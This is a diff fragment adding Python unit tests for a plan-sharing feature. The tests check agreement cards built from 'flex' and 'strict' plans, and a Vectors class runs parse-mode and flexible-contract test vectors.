+        self.assertEqual(why, "")
+        self.assertEqual(strict["steps"], plan_share.CARD_STEPS)
+        # the local agreement card
+        plan_store.write("flex", FLEX)
+        text, plan_, sha, st = plan.load("flex")
+        posts, spec, bad = plan.card_agree(config_mod.load(), "flex", plan_, text, sha, st, ["alice"])
+        self.assertEqual(bad, [])
+        self.assertIn(tr(config_mod.load(), "ask.mode_flexible"), spec["steps"])
+        plan_store.write("strict", STRICT)
+        text, plan_, sha, st = plan.load("strict")
+        posts, spec, bad = plan.card_agree(config_mod.load(), "strict", plan_, text, sha, st, ["alice"])
+        self.assertEqual(bad, [])
+        self.assertNotIn(tr(config_mod.load(), "ask.mode_flexible"), spec["steps"])
+
+
+class Vectors(PlanWorld):
+    def test_parse_modes_vectors(self):
+        from test_vectors import ParseModes
+        ParseModes("test_vectors").test_vectors()
+
+    def test_flexible_contract_vectors(self):
+        from test_vectors import FlexibleContract
+        FlexibleContract("test_vectors").test_vectors()
